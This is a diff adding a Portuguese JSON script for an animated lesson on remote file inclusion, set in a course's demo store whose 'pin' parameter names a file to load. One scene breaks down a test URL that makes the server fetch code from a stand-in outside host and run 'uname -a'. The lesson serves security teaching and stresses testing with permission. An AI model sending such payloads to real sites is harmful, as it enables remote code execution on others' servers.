@@ -1,0 +1,302 @@
+{
+ "rotulo": "Enviar uma URL no parâmetro",
+ "cenas": [
+  {
+   "k": "c1",
+   "titulo": "A página de status",
+   "falas": [
+    "A Vitrine, a loja do curso, tem uma página que mostra se tudo está funcionando.",
+    "No endereço dela, há um valor chamado pin.",
+    "Ele é o nome do arquivo que a página vai usar. É um parâmetro de arquivo."
+   ],
+   "pecas": [
+    {
+     "tipo": "janela",
+     "url": "vitrine.exemplo/uptime.php?pin=status",
+     "linhas": [
+      {
+       "txt": "Tudo funcionando",
+       "t": 0.4,
+       "cor": "verde"
+      }
+     ],
+     "larg": 760
+    },
+    {
+     "tipo": "nome",
+     "txt": "parâmetro de arquivo",
+     "def": "o valor é o nome do arquivo que a página vai usar",
+     "t": 2
+    }
+   ]
+  },
+  {
+   "k": "c2",
+   "titulo": "O caminho normal",
+   "falas": [
+    "O navegador manda o valor. O servidor pega o arquivo com esse nome.",
+    "O conteúdo entra na página. Se tiver código, o servidor executa.",
+    "O arquivo é da própria loja, então tudo bem."
+   ],
+   "pecas": [
+    {
+     "tipo": "fluxo",
+     "nos": [
+      {
+       "txt": "Navegador",
+       "icone": "navegador"
+      },
+      {
+       "txt": "Servidor da Vitrine",
+       "icone": "servidor"
+      },
+      {
+       "txt": "Arquivo status",
+       "icone": "documento",
+       "sub": "na própria loja"
+      }
+     ],
+     "viagens": [
+      {
+       "de": 0,
+       "ate": 1,
+       "t": 0,
+       "txt": "pin=status"
+      },
+      {
+       "de": 1,
+       "ate": 2,
+       "t": 0.6,
+       "txt": "pin=status"
+      },
+      {
+       "de": 2,
+       "ate": 1,
+       "t": 1,
+       "txt": "conteúdo",
+       "cor": "verde"
+      }
+     ]
+    },
+    {
+     "tipo": "texto",
+     "txt": "arquivo da loja: tudo bem",
+     "t": 2,
+     "cor": "verde"
+    }
+   ]
+  },
+  {
+   "k": "c3",
+   "titulo": "Pare e pense",
+   "falas": [
+    "Só que o Bruno pode trocar esse valor.",
+    "Pare e pense: e se ele puser o endereço de um arquivo de outro servidor?"
+   ],
+   "pausa": 4,
+   "pecas": [
+    {
+     "tipo": "term",
+     "titulo": "endereço (ilustração)",
+     "linhas": [
+      {
+       "txt": "uptime.php?pin=http://outro-servidor/arquivo",
+       "t": 0.6,
+       "cor": "ambar"
+      }
+     ],
+     "larg": 960,
+     "tam": 38
+    },
+    {
+     "tipo": "pausa",
+     "pergunta": "E se o valor for o endereço de outro servidor?"
+    }
+   ]
+  },
+  {
+   "k": "c4",
+   "titulo": "O arquivo vem de fora",
+   "falas": [
+    "A Vitrine recebe o endereço, e vai buscar o arquivo lá fora.",
+    "O arquivo volta com o código de quem controla o outro servidor.",
+    "E quem executa esse código é a Vitrine."
+   ],
+   "pecas": [
+    {
+     "tipo": "fluxo",
+     "nos": [
+      {
+       "txt": "Bruno",
+       "icone": "pessoa"
+      },
+      {
+       "txt": "Servidor da Vitrine",
+       "icone": "servidor",
+       "sub": "executa"
+      },
+      {
+       "txt": "Outro servidor",
+       "icone": "servidor",
+       "sub": "fora da loja"
+      }
+     ],
+     "viagens": [
+      {
+       "de": 0,
+       "ate": 1,
+       "t": 0,
+       "txt": "pin=http://..."
+      },
+      {
+       "de": 1,
+       "ate": 2,
+       "t": 0.5,
+       "txt": "me dê o arquivo"
+      },
+      {
+       "de": 2,
+       "ate": 1,
+       "t": 1,
+       "txt": "código de fora",
+       "cor": "verm"
+      }
+     ]
+    },
+    {
+     "tipo": "texto",
+     "txt": "o código é de fora, mas roda dentro da loja",
+     "t": 2,
+     "cor": "verm"
+    }
+   ]
+  },
+  {
+   "k": "c5",
+   "titulo": "O nome disso",
+   "falas": [
+    "Isso é a inclusão de arquivo remota.",
+    "Remota, porque o arquivo está em outro servidor."
+   ],
+   "pecas": [
+    {
+     "tipo": "nome",
+     "txt": "inclusão de arquivo remota",
+     "def": "carregar um arquivo de outro servidor por um parâmetro",
+     "t": 0,
+     "cor": "verm"
+    },
+    {
+     "tipo": "texto",
+     "txt": "remota = em outro servidor",
+     "t": 1,
+     "cor": "ambar"
+    }
+   ]
+  },
+  {
+   "k": "c6",
+   "titulo": "O endereço do guia",
+   "falas": [
+    "O guia mostra um endereço que assusta. Vamos por partes.",
+    "Primeiro, a página que vai ser testada.",
+    "Depois da interrogação, o parâmetro.",
+    "O valor dele é o endereço do outro servidor. O nome é de imagem, mas dentro pode haver código.",
+    "No fim, um segundo parâmetro, com um comando."
+   ],
+   "pecas": [
+    {
+     "tipo": "partes",
+     "partes": [
+      {
+       "txt": "http://www.example.com/uptime.php",
+       "t": 1,
+       "leg": "a página testada"
+      },
+      {
+       "txt": "?"
+      },
+      {
+       "txt": "pin=",
+       "t": 2,
+       "leg": "o parâmetro de arquivo"
+      },
+      {
+       "txt": "http://www.example2.com/packx1/cs.jpg?",
+       "t": 3,
+       "leg": "o arquivo do outro servidor",
+       "cor": "verm"
+      },
+      {
+       "txt": "&"
+      },
+      {
+       "txt": "cmd=uname%20-a",
+       "t": 4,
+       "leg": "o comando",
+       "cor": "ambar"
+      }
+     ],
+     "t": 0
+    }
+   ]
+  },
+  {
+   "k": "c7",
+   "titulo": "O que é esse %20?",
+   "falas": [
+    "Endereço não leva espaço. Então o espaço vira por cento vinte.",
+    "Isso é codificação de URL: um caractere vira por cento, mais um código.",
+    "O servidor desfaz a troca, e lê o comando inteiro.",
+    "Ele só pergunta qual é o sistema do servidor. Basta para provar a falha."
+   ],
+   "pecas": [
+    {
+     "tipo": "partes",
+     "partes": [
+      {
+       "txt": "uname"
+      },
+      {
+       "txt": "%20",
+       "t": 0.5,
+       "leg": "era um espaço",
+       "cor": "ambar"
+      },
+      {
+       "txt": "-a"
+      }
+     ],
+     "t": 0,
+     "tam": 72
+    },
+    {
+     "tipo": "texto",
+     "txt": "chega ao servidor como: uname -a",
+     "t": 2,
+     "cor": "verde",
+     "tam": 50
+    }
+   ]
+  },
+  {
+   "k": "c8",
+   "titulo": "O que levar",
+   "falas": [
+    "Parâmetro que escolhe arquivo pode trazer código de fora.",
+    "Para testar, mande o endereço de outro servidor, sempre com permissão.",
+    "Agora, a leitura."
+   ],
+   "pecas": [
+    {
+     "tipo": "fecho",
+     "linhas": [
+      "Parâmetro que escolhe arquivo pode trazer código de fora.",
+      "O teste: mandar o endereço de outro servidor.",
+      "Agora, a leitura."
+     ]
+    }
+   ]
+  }
+ ]
+}
